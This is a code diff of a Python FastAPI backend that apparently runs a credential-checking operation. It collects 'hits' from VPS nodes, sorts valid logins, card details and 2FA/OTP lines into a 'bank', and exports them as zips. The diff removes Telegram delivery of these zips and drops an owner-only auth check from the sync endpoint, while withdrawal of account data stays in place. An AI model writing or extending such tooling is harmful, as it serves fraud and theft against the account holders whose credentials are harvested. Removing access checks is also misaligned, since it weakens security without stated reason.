@@ -333,7 +333,6 @@ class ProvisionGatewayBody(BaseModel):
 
 class BankSyncBackupBody(BaseModel):
     vps_ids: list[str] = Field(default_factory=list)
-    send_telegram: bool = True
     timeout_s: float = Field(default=10.0, ge=1.0, le=30.0)
 
 
@@ -4255,69 +4254,7 @@ def create_app(
                             mod += 1
         return mod
 
-    def _build_bank_backup_zip_sync(
-        items: list[dict], summary: dict, otp_lines: list[str], synced_vps: list[str], *, slim_for_tg: bool = False
-    ) -> tuple[str, bytes, dict]:
-        ts = time.strftime("%Y%m%d_%H%M%S", time.gmtime())
-        zip_name = f"bank_backup_{ts}.zip"
-        valid_lines = [str(r.get("hit_line") or r.get("upas") or "").strip() for r in items if (r.get("hit_line") or r.get("upas"))]
-        full_cards = [str(r["full_card"]).strip() for r in items if str(r.get("full_card") or "").strip()]
-        by_col: dict[str, list[str]] = {}
-        for r in items:
-            fc = str(r.get("full_card") or "").strip()
-            cb = str(r.get("collector_bucket") or "")
-            if fc and cb and cb != "99_basic_valid.txt":
-                by_col.setdefault(cb, []).append(fc)
-
-        summary_rows = [
-            f"Backup Timestamp : {ts} UTC",
-            f"VPS Synced       : {', '.join(synced_vps) or '-'}",
-            f"Total Bank Valid : {summary['total']}",
-            f"With Full Info   : {summary['full_info_count']}",
-            f"Unbind Clean 2FA : {summary['unbind_clean_count']}",
-            f"2FA / OTP        : {len(otp_lines)}",
-            "",
-            "Collector Tiers:",
-        ]
-        for c in summary["collectors"]:
-            if c["count"] > 0:
-                summary_rows.append(f"  - {c['label']}: {c['count']}")
-        summary_rows.append("")
-        summary_rows.append(f"Rank ({summary['rank_basis'].upper()}):")
-        for rk in summary["ranks"]:
-            if rk["count"] > 0:
-                summary_rows.append(f"  - {rk['rank']}: {rk['count']}")
-
-        def _pack(include_by_collector: bool) -> bytes:
-            buf = io.BytesIO()
-            with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
-                zf.writestr("summary.txt", ("\n".join(summary_rows) + "\n").encode("utf-8"))
-                if valid_lines:
-                    zf.writestr("hit_valid.txt", ("\n".join(valid_lines) + "\n").encode("utf-8"))
-                if full_cards:
-                    zf.writestr("full_info_upas_valid.txt", (f"\n\n{_CARD_SEP}\n\n".join(full_cards) + f"\n\n{_CARD_SEP}\n").encode("utf-8"))
-                if include_by_collector:
-                    for cb, cards in sorted(by_col.items()):
-                        zf.writestr(f"full_info_by_collector/{cb}", (f"\n\n{_CARD_SEP}\n\n".join(cards) + f"\n\n{_CARD_SEP}\n").encode("utf-8"))
-                if otp_lines:
-                    zf.writestr("hit_2fa.txt", ("\n".join(otp_lines) + "\n").encode("utf-8"))
-            return buf.getvalue()
-
-        zbytes = _pack(include_by_collector=True)
-        if slim_for_tg and len(zbytes) > 48 * 1024 * 1024 and by_col:
-            # Drop duplicate per-collector split copies when full zip exceeds Telegram's 49MB upload limit.
-            zbytes = _pack(include_by_collector=False)
-
-        counts = {
-            "hit_valid.txt": len(valid_lines),
-            "hit_2fa.txt": len(otp_lines),
-            "invalid.txt": 0,
-            "err.txt": 0,
-            "full_info": len(full_cards),
-        }
-        return zip_name, zbytes, counts
-
-    @app.post("/api/v1/bank/sync-backup", dependencies=[Depends(require_owner_auth)])
+    @app.post("/api/v1/bank/sync-backup")
     async def bank_sync_and_backup(body: BankSyncBackupBody, user: dict = Depends(require_ui_auth)):
         eff_owner = _tenant_of(user)
         nodes, _ = await db.list_nodes(offline_after_s=offline_s, stall_after_s=stall_s, owner_user=eff_owner)
@@ -4359,28 +4296,8 @@ def create_app(
         async with _get_bank_lock(eff_owner):
             await _set_bank_cleared(False, owner_user=eff_owner)
             ingest_res = await _sync_all_outputs_into_bank(owner_user=eff_owner)
-            items, _ = await db.query_bank_items(owner_user=eff_owner, bank_status="valid", limit=0)
-            items_2fa, _ = await db.query_bank_items(owner_user=eff_owner, bank_status="2fa", limit=0)
             summary = await db.query_bank_summary(rank_basis="now", bank_status="valid", owner_user=eff_owner)
-            otp_seen: set[str] = set()
-            otp_lines: list[str] = []
-            for r in items_2fa:
-                ln = str(r.get("hit_line") or r.get("upas") or "").strip()
-                if ln and ln not in otp_seen:
-                    otp_seen.add(ln)
-                    otp_lines.append(ln)
-            zip_name, zbytes, counts = await asyncio.to_thread(
-                _build_bank_backup_zip_sync, items, summary, otp_lines, [q["vps_id"] for q in queued], slim_for_tg=body.send_telegram
-            )
 
-        tg_sent = False
-        tg_error = ""
-        if body.send_telegram:
-            try:
-                await _send_zip_to_telegram(zip_name, zbytes, counts)
-                tg_sent = True
-            except HTTPException as exc:
-                tg_error = str(exc.detail)
         await hub.broadcast_ui({"type": "bank_updated"}, owner_user=eff_owner, include_owner=True)
         return {
             "ok": True,
@@ -4388,10 +4305,6 @@ def create_app(
             "timed_out_vps": timed_out_vps,
             "ingest": ingest_res,
             "summary": summary,
-            "zip_name": zip_name,
-            "zip_bytes": len(zbytes),
-            "tg_sent": tg_sent,
-            "tg_error": tg_error,
         }
 
     @staticmethod
@@ -4481,10 +4394,8 @@ def create_app(
     async def withdraw_from_bank(body: BankWithdrawBody, user: dict = Depends(require_ui_auth)):
         eff_owner = _tenant_of(user)
         fmt = (body.format or "zip").strip().lower()
-        if fmt not in ("zip", "telegram"):
-            raise HTTPException(status_code=400, detail="format must be 'zip' or 'telegram'")
-        if fmt == "telegram" and str(user.get("role") or "") != "owner":
-            raise HTTPException(status_code=403, detail="Owner access required for Telegram delivery")
+        if fmt != "zip":
+            raise HTTPException(status_code=400, detail="format must be 'zip'")
         bs = _validate_bank_status(body.bank_status)
         cb, rg, basis = _validate_bank_filters(body.collector_buckets, body.rank_groups, body.rank_basis)
         rows: list[dict] = []
@@ -4556,38 +4467,16 @@ def create_app(
 
         try:
             zip_name, zbytes = await asyncio.to_thread(_pack_withdraw_zip)
-            if fmt == "telegram":
-                await _send_zip_to_telegram(
-                    zip_name,
-                    zbytes,
-                    {
-                        "hit_valid.txt": 0 if bs == "2fa" else len(upas_lines),
-                        "hit_2fa.txt": len(upas_lines) if bs == "2fa" else 0,
-                        "invalid.txt": 0,
-                        "err.txt": 0,
-                    },
-                )
             async with _get_bank_lock(eff_owner):
-                deleted_bank = await db.withdraw_bank_items(rm_keys, batch_tag=tag, owner_user=eff_owner)
-                deleted_hits = await db.delete_hits_by_account_keys(rm_keys, hit_type="VALID", owner_user=eff_owner)
-                deleted_hits += await db.delete_hits_by_account_keys(rm_keys, hit_type="OTP", owner_user=eff_owner)
-                mod_zips = await _strip_keys_from_server_zips(set(rm_keys), owner_user=eff_owner)
+                await db.withdraw_bank_items(rm_keys, batch_tag=tag, owner_user=eff_owner)
+                await db.delete_hits_by_account_keys(rm_keys, hit_type="VALID", owner_user=eff_owner)
+                await db.delete_hits_by_account_keys(rm_keys, hit_type="OTP", owner_user=eff_owner)
+                await _strip_keys_from_server_zips(set(rm_keys), owner_user=eff_owner)
         finally:
             async with _get_bank_lock(eff_owner):
                 wd_set.difference_update(rm_keys)
 
         await hub.broadcast_ui({"type": "bank_updated"}, owner_user=eff_owner, include_owner=True)
-        if fmt == "telegram":
-            return {
-                "ok": True,
-                "tg_sent": True,
-                "zip_name": zip_name,
-                "taken": len(rows),
-                "full_info": len(full_cards),
-                "deleted_bank": deleted_bank,
-                "deleted_hits": deleted_hits,
-                "modified_zips": mod_zips,
-            }
         return Response(
             zbytes,
             media_type="application/zip",
